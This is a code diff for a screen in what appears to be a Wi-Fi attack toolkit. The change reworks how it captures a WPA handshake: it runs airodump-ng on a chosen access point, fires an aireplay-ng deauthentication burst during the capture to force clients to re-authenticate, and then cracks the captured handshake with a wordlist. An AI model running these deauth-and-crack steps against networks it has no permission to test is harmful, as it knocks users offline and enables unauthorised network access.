@@ -13,6 +13,7 @@
 #include "loot.h"
 #include "network.h"
 #include "theme.h"
+#include "ui_const.h"
 #include "wifi_monitor.h"
 #include "wordlists.h"
 
@@ -46,10 +47,8 @@ void HandshakeCrackScreen::start_module() {
     }
     interface_ = platform::pick_monitor_interface();
     if (interface_.empty()) {
-        interface_ = platform::default_route_interface();
-    }
-    if (interface_.empty()) {
-        set_state(State::Unavailable, "No wireless interface found.");
+        set_state(State::Unavailable,
+                  "No dedicated Wi-Fi radio for monitor mode (wlan0 is the uplink and is never switched).");
         return;
     }
     stopped_ = false;
@@ -74,12 +73,25 @@ void HandshakeCrackScreen::stop_module() {
         return;
     }
     stopped_ = true;
+    clear_timers();
     runner_.stop();
-    if (!monitor_iface_.empty()) {
+    kick_runner_.stop();
+    if (!monitor_iface_.empty() || !interface_.empty()) {
         platform::cleanup_monitor(interface_, monitor_iface_);
         monitor_iface_.clear();
     }
     phase_ = Phase::Idle;
+}
+
+void HandshakeCrackScreen::clear_timers() {
+    if (kick_timer_) {
+        lv_timer_delete(kick_timer_);
+        kick_timer_ = nullptr;
+    }
+    if (capture_timer_) {
+        lv_timer_delete(capture_timer_);
+        capture_timer_ = nullptr;
+    }
 }
 
 void HandshakeCrackScreen::build_module(lv_obj_t* module_area) {
@@ -134,17 +146,11 @@ void HandshakeCrackScreen::on_output(const std::string& text, bool exited) {
         if (output_.size() < 64 * 1024) {
             output_ += text;
         }
-        if (exited) {
-            // Capture finished (user stopped it or it ended): try the kick.
-            start_kick();
-        }
-        return;
-    }
-    if (phase_ == Phase::Kick) {
-        if (output_.size() < 64 * 1024) {
-            output_ += text;
-        }
-        if (exited) {
+        if (exited && !capture_finishing_) {
+            // airodump exited on its own (error or external stop): finish the
+            // capture phase and attempt the crack on whatever was written.
+            clear_timers();
+            kick_runner_.stop();
             start_crack();
         }
         return;
@@ -225,7 +231,7 @@ void HandshakeCrackScreen::show_aps() {
         for (const model::ApInfo& ap : aps_) {
             std::ostringstream row;
             row << ap.bssid << "  ch" << ap.channel << "  " << ap.signal_dbm << " dBm  " << ap.security;
-            list_->add_row(ap.ssid.empty() ? ap.bssid : ap.ssid, row.str());
+            list_->add_row(ap.ssid.empty() ? ap.bssid : ap.ssid, row.str(), true, view::ICON_HANDSHAKE);
         }
         list_->focus_selected();
     }
@@ -256,12 +262,49 @@ void HandshakeCrackScreen::start_capture(std::size_t ap_index) {
         lv_label_set_text(status_label_, ("Capturing handshake from " + target_bssid_ + " (ch" +
                                           std::to_string(target_channel_) + ") on " + monitor_iface_ + " ...").c_str());
     }
-    // Bounded capture: 60s. The kick below forces the handshake.
-    const std::vector<std::string> argv = {"airodump-ng", "--band", "abg", "--channel",
-                                           std::to_string(target_channel_), "--bssid", target_bssid_,
-                                           "-w", cap_prefix_, monitor_iface_};
-    if (!runner_.start(argv, &HandshakeCrackScreen::on_output_trampoline, this, {}, true)) {
+    capture_finishing_ = false;
+    if (!runner_.start({"airodump-ng", "--band", "abg", "--channel", std::to_string(target_channel_),
+                        "--bssid", target_bssid_, "--output-format", "pcap", "-w", cap_prefix_, monitor_iface_},
+                       &HandshakeCrackScreen::on_output_trampoline, this, {}, true)) {
         set_state(State::Failed, "Could not start airodump-ng.");
+        return;
+    }
+    // Capture runs for 20 s; the deauth kick fires at 3 s while airodump is
+    // still active so the re-auth EAPOL frames are actually captured.
+    kick_timer_ = lv_timer_create(kick_timer_cb, 3000, this);
+    capture_timer_ = lv_timer_create(capture_timer_cb, 20000, this);
+    if (kick_timer_) {
+        lv_timer_set_auto_delete(kick_timer_, false);
+        lv_timer_set_repeat_count(kick_timer_, 1);
+    }
+    if (capture_timer_) {
+        lv_timer_set_auto_delete(capture_timer_, false);
+        lv_timer_set_repeat_count(capture_timer_, 1);
+    }
+}
+
+void HandshakeCrackScreen::kick_timer_cb(lv_timer_t* timer) {
+    auto* self = static_cast<HandshakeCrackScreen*>(lv_timer_get_user_data(timer));
+    if (!self) {
+        return;
+    }
+    self->kick_timer_ = nullptr;
+    lv_timer_delete(timer);
+    if (self->stopped_ || self->phase_ != Phase::Capture) {
+        return;
+    }
+    self->start_kick();
+}
+
+void HandshakeCrackScreen::capture_timer_cb(lv_timer_t* timer) {
+    auto* self = static_cast<HandshakeCrackScreen*>(lv_timer_get_user_data(timer));
+    if (!self) {
+        return;
+    }
+    self->capture_timer_ = nullptr;
+    lv_timer_delete(timer);
+    if (!self->stopped_ && self->phase_ == Phase::Capture) {
+        self->finish_capture();
     }
 }
 
@@ -269,16 +312,34 @@ void HandshakeCrackScreen::start_kick() {
     if (stopped_) {
         return;
     }
-    phase_ = Phase::Kick;
     if (status_label_) {
-        lv_label_set_text(status_label_, "Deauth kick (5 deauths) ...");
+        lv_label_set_text(status_label_, "Deauth kick while capturing ...");
     }
-    // 5 deauth packets forces the client to re-auth and hands airodump the
-    // EAPOL handshake.
+    // 5 deauth packets forces a client to re-auth while airodump is running,
+    // so the EAPOL handshake lands in the capture.
     const std::vector<std::string> argv = {"aireplay-ng", "--deauth", "5", "-a", target_bssid_, monitor_iface_};
-    if (!runner_.start(argv, &HandshakeCrackScreen::on_output_trampoline, this, {}, true)) {
-        set_state(State::Failed, "Could not start deauth kick.");
+    if (!kick_runner_.start(argv, &HandshakeCrackScreen::kick_output_trampoline, this, {}, true)) {
+        append_log("deauth kick failed to start\n");
     }
+}
+
+void HandshakeCrackScreen::kick_output_trampoline(void* owner, const std::string& text, bool exited) {
+    (void)exited;
+    auto* self = static_cast<HandshakeCrackScreen*>(owner);
+    if (self && !self->stopped_) {
+        self->append_log(text);
+    }
+}
+
+void HandshakeCrackScreen::finish_capture() {
+    if (capture_finishing_ || stopped_) {
+        return;
+    }
+    capture_finishing_ = true;
+    clear_timers();
+    kick_runner_.stop();
+    runner_.stop();
+    start_crack();
 }
 
 void HandshakeCrackScreen::start_crack() {
@@ -289,7 +350,7 @@ void HandshakeCrackScreen::start_crack() {
     const std::string wordlist = platform::find_wordlist();
     if (wordlist.empty()) {
         set_state(State::Failed,
-                  "No wordlist. Run the Wi-Fi attack screen's wordlist download first, or set THREATMATRIX_WORDLIST.");
+                  "No wordlist. Run System > Download wordlist (network required), or set THREATMATRIX_WORDLIST.");
         return;
     }
     if (status_label_) {
